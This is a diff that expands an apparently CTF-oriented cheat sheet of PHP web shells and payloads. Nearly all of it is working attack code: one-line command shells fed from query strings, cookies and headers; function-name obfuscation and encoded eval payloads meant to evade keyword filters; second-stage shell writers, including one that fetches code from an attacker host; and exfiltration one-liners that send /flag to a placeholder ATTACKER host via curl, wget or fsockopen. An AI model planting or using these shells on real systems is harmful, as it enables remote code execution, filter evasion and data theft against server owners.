@@ -37,10 +37,16 @@ Small command shells:
 ```php
 <?=`$_GET[0]`?>
 <?=`$_REQUEST[0]`?>
+<?=`$_COOKIE[0]`?>
 <?=$_GET[0]($_GET[1]);?>
+<?=($_GET[0])($_GET[1]);?>
+<?=$f=$_GET[0];$f($_GET[1]);?>
 <?=system($_GET[0]);?>
+<?=exec($_GET[0]);?>
 <?=passthru($_GET[0]);?>
 <?=shell_exec($_GET[0]);?>
+<?=system($_SERVER['HTTP_X_CMD']);?>
+<?=shell_exec(getenv('HTTP_X_CMD'));?>
 <?php system($_GET[0]); ?>
 <?php passthru($_REQUEST[0]); ?>
 <?php echo shell_exec($_POST[0]); ?>
@@ -68,33 +74,213 @@ Call:
 curl -X POST http://HOST/shell.php -d '0=id'
 ```
 
+Request sources:
+
+```php
+<?php system($_POST['cmd']); ?>
+<?php system($_COOKIE['cmd']); ?>
+<?php system($_SERVER['HTTP_X_CMD']); ?>
+<?php system(getenv('HTTP_X_CMD')); ?>
+<?php $j=json_decode(file_get_contents('php://input'),true);system($j['cmd']); ?>
+<?php parse_str(file_get_contents('php://input'),$p);system($p['cmd']); ?>
+```
+
+```bash
+curl -H 'X-Cmd: id' http://HOST/shell.php
+curl -b 'cmd=id' http://HOST/shell.php
+curl -H 'Content-Type: application/json' -d '{"cmd":"id"}' http://HOST/shell.php
+```
+
+More command runners:
+
+```php
+<?=`id`;?>
+<?=`$_GET[0]`;?>
+<?php echo shell_exec($_GET[0]); ?>
+<?php $o=[];exec($_GET[0],$o);echo implode("\n",$o); ?>
+<?php $h=popen($_GET[0],'r');while(!feof($h)){echo fread($h,4096);}pclose($h); ?>
+<?php $p=proc_open($_GET[0],[1=>['pipe','w']],$pipes);echo stream_get_contents($pipes[1]); ?>
+<?php pcntl_exec('/bin/sh',['-c',$_GET[0]]); ?>
+```
+
+`exec()` returns only the last output line unless you collect `$o`. Backticks and `shell_exec()` return the full output string. `pcntl_exec()` is CLI-only and usually unavailable in web SAPIs.
+
+### Function Name Obfuscation
+
+Use when `system`, `exec`, `shell_exec`, `assert`, `eval`, or `passthru` is matched as a literal string:
+
+```php
+<?=$_=strrev('metsys');$_($_GET[0]);?>
+<?=$_=strrev('tressa');$_($_GET[0]);?>
+<?=$_=str_rot13('flfgrz');$_($_GET[0]);?>
+<?=$_=str_rot13('nffreg');$_($_GET[0]);?>
+<?=$_=base64_decode('c3lzdGVt');$_($_GET[0]);?>
+<?=$_=base64_decode('cGFzc3RocnU=');$_($_GET[0]);?>
+<?=$_=hex2bin('73797374656d');$_($_GET[0]);?>
+<?=$_=implode('',['s','y','s','t','e','m']);$_($_GET[0]);?>
+<?=$_=chr(115).chr(121).chr(115).chr(116).chr(101).chr(109);$_($_GET[0]);?>
+<?=$_=('sys'.'tem');$_($_GET[0]);?>
+<?=$_=('s'.'y'.'s'.'t'.'e'.'m');$_($_GET[0]);?>
+<?=$_=('!!!!!!'^'RXRUDL');$_($_GET[0]);?>
+<?=$_=("\x73\x79\x73\x74\x65\x6d");$_($_GET[0]);?>
+<?=$_=("\163\171\163\164\145\155");$_($_GET[0]);?>
+<?=(strrev('metsys'))($_GET[0]);?>
+<?=call_user_func(strrev('metsys'),$_GET[0]);?>
+```
+
+Works as `?0=id` or `?0=cat%20/flag*`.
+
+`strrev()` maps `system` -> `metsys`, `assert` -> `tressa`, `passthru` -> `urhtssap`, and `shell_exec` -> `cexe_llehs`. `str_rot13()` maps `system` -> `flfgrz` and `assert` -> `nffreg`.
+
+Generate names locally:
+
+```php
+<?php
+$f = 'system';
+echo strrev($f), "\n";
+echo str_rot13($f), "\n";
+echo base64_encode($f), "\n";
+echo bin2hex($f), "\n";
+echo implode(',', array_map('ord', str_split($f))), "\n";
+?>
+```
+
+```text
+metsys
+flfgrz
+c3lzdGVt
+73797374656d
+115,121,115,116,101,109
+```
+
+### Legacy Eval-Like Sinks
+
+Use when `eval` is filtered or you need an older code-execution primitive:
+
+```php
+<?php eval($_POST[0]); ?>
+<?php assert($_GET[0]); ?>
+<?php @assert($_POST[0]); ?>
+<?php $f=create_function('',$_GET[0]);$f(); ?>
+<?php preg_replace('/.*/e',$_GET[0],'.'); ?>
+<?php preg_replace('/x/e','system("id")','x'); ?>
+```
+
+Send raw PHP code without tags, for example `0=system('id');` (for `preg_replace` `/e`, send an expression such as `system('id')`).
+
+- `assert()` evaluates string input in PHP 5 and PHP 7; it no longer evaluates strings in PHP 8.
+- `preg_replace()` with `/e` is removed in PHP 7.
+- `create_function()` is deprecated in PHP 7.2 and removed in PHP 8.
+- `eval()` is a language construct, not a function, so `disable_functions` cannot disable it directly.
+
+### Encoded Eval Payloads
+
+When the code body is logged, filtered, or blocked by keyword, encode it before `eval`:
+
+```php
+<?php eval($_POST[0]); ?>
+<?php eval(base64_decode($_POST[0])); ?>
+<?php eval(str_rot13($_POST[0])); ?>
+<?php eval(strrev($_POST[0])); ?>
+<?php eval(hex2bin($_POST[0])); ?>
+<?php eval(urldecode($_POST[0])); ?>
+<?php eval(rawurldecode($_POST[0])); ?>
+<?php eval(convert_uudecode($_POST[0])); ?>
+<?php eval(gzinflate(base64_decode($_POST[0]))); ?>
+<?php eval(gzuncompress(base64_decode($_POST[0]))); ?>
+```
+
+Send PHP code without `<?php` tags, for example `system($_GET[0]);`.
+
+Hardcoded examples:
+
+```php
+<?php eval(base64_decode('c3lzdGVtKCRfR0VUWzBdKTs=')); ?>
+<?php eval(str_rot13('flfgrz($_TRG[0]);')); ?>
+<?php eval(gzinflate(base64_decode('K64sLknN1VCJd3cNiTaI1bQGAA=='))); ?>
+<?php eval(gzuncompress(base64_decode('eJwrriwuSc3VUIl3dw2JNojVtAYAN0sFfQ=='))); ?>
+```
+
+Generators:
+
+```php
+<?php
+$code = 'system($_GET[0]);';
+echo "base64:  ", base64_encode($code), "\n";
+echo "rot13:   ", str_rot13($code), "\n";
+echo "reverse: ", strrev($code), "\n";
+echo "hex:     ", bin2hex($code), "\n";
+echo "gzinflate:", base64_encode(gzdeflate($code)), "\n";
+echo "gzuncompress:", base64_encode(gzcompress($code)), "\n";
+?>
+```
+
+```python
+import base64
+import zlib
+
+code = b"system($_GET[0]);"
+
+raw = zlib.compressobj(9, zlib.DEFLATED, -15)
+deflated = raw.compress(code) + raw.flush()
+print("gzinflate:", base64.b64encode(deflated).decode())
+print("gzuncompress:", base64.b64encode(zlib.compress(code)).decode())
+```
+
 Read-only flag shells when command execution is blocked:
 
 ```php
 <?=file_get_contents("/flag")?>
 <?=readfile("/flag")?>
 <?=highlight_file(__FILE__)?>
+<?=show_source("/var/www/html/index.php")?>
 <?=print_r(scandir("/"))?>
-<?=var_dump(glob("/*"))?>
+<?=var_dump(glob("/flag*"))?>
 <?=implode("\n",glob("/*"))?>
+<?=implode("\n",file("/etc/passwd"))?>
+<?=base64_encode(file_get_contents("/flag"))?>
+<?=json_encode(scandir("/"))?>
+<?php $d=new DirectoryIterator("/");foreach($d as $f)echo $f."\n";?>
 ```
 
 Write a second-stage shell:
 
 ```php
-<?=file_put_contents("/tmp/s.php","<?=`$_GET[0]`?>")?>
+<?=file_put_contents("/tmp/s.php",'<?=`$_GET[0]`?>')?>
+<?=file_put_contents("/tmp/s.php",base64_decode("PD89YCRfR0VUWzBdYDs/Pg=="))?>
+<?=file_put_contents($_GET[0],file_get_contents('php://input'))?>
 <?=copy("http://ATTACKER/s.txt","/tmp/s.php")?>
-<?=fwrite(fopen("/tmp/s.php","w"),"<?=$_GET[0]($_GET[1]);?>")?>
+<?=file_put_contents("/tmp/s.php",file_get_contents("http://ATTACKER/s.txt"))?>
+<?=fwrite(fopen("/tmp/s.php","w"),'<?=$_GET[0]($_GET[1]);?>')?>
+<?=move_uploaded_file($_FILES["f"]["tmp_name"],"/tmp/s.php")?>
+<?=rename("/tmp/upload","/var/www/html/s.php")?>
 ```
+
+Write arbitrary content from the request body to a chosen path:
+
+```bash
+curl 'http://HOST/shell.php?0=/var/www/html/s.php' --data-binary '<?=`$_GET[0]`?>'
+```
+
+`copy()` and `file_get_contents()` on `http://` need `allow_url_fopen=On`. `move_uploaded_file()` needs a multipart upload with field `f`.
 
 Callback helpers:
 
 ```php
-<?=call_user_func($_GET[0],$_GET[1]);?>
-<?=call_user_func_array($_GET[0],$_GET[1]);?>
-<?=array_map($_GET[0],[$_GET[1]]);?>
-<?=filter_var($_GET[1],FILTER_CALLBACK,["options"=>$_GET[0]]);?>
+<?php call_user_func($_GET[0],$_GET[1]);?>
+<?php call_user_func_array($_GET[0],$_GET[1]);?>
+<?php array_map($_GET[0],[$_GET[1]]);?>
+<?php array_map($_GET[0],array_slice($_GET,1));?>
+<?php array_filter([$_GET[1]],$_GET[0]);?>
+<?php filter_var($_GET[1],FILTER_CALLBACK,["options"=>$_GET[0]]);?>
+<?php register_shutdown_function($_GET[0],$_GET[1]);?>
+<?php (new ReflectionFunction($_GET[0]))->invoke($_GET[1]);?>
+<?php Closure::fromCallable($_GET[0])($_GET[1]);?>
 ```
+
+If the callback returns a value instead of printing, wrap the call in `echo` or use `print_r`/`var_dump` as the callback.
+
+For `call_user_func`, pass `?0=system&1=id`. For `call_user_func_array`, pass the arguments as an array: `?0=system&1[]=id`.
 
 ```text
 ?0=system&1=id
@@ -125,6 +311,36 @@ Nested call for functions that do not print:
 ```text
 ?0=print_r&1=file_get_contents&2=/flag.txt
 ?0=var_dump&1=scandir&2=/
+```
+
+### Blind, Staged, and Exfil
+
+Capture output when the response is empty or direct command output is blocked:
+
+```php
+<?php system($_GET[0]." > /tmp/o 2>&1");echo file_get_contents("/tmp/o"); ?>
+<?php echo shell_exec($_GET[0]." 2>&1"); ?>
+<?php file_put_contents("/tmp/o",shell_exec($_GET[0]));echo file_get_contents("/tmp/o"); ?>
+```
+
+```text
+?0=cat%20/flag*
+?0=ls%20-la%20/var/www/html
+```
+
+Exfiltrate over HTTP when you cannot read the response:
+
+```php
+<?=shell_exec('curl -s "http://ATTACKER/?x=$(cat /flag | base64 -w0)"')?>
+<?=file_get_contents('http://ATTACKER/?x='.urlencode(file_get_contents('/flag')))?>
+<?=shell_exec('curl -F f=@/flag http://ATTACKER/')?>
+<?=shell_exec('wget -qO- --post-file=/flag http://ATTACKER/')?>
+```
+
+If `allow_url_fopen=Off` or outbound HTTP tools are missing, try `fsockopen()`:
+
+```php
+<?php $s=fsockopen('ATTACKER',80);fwrite($s,"GET /?x=".urlencode(file_get_contents('/flag'))." HTTP/1.0\r\nHost: ATTACKER\r\n\r\n");?>
 ```
 
 Keep these older constrained payloads around; they are still useful in filters:
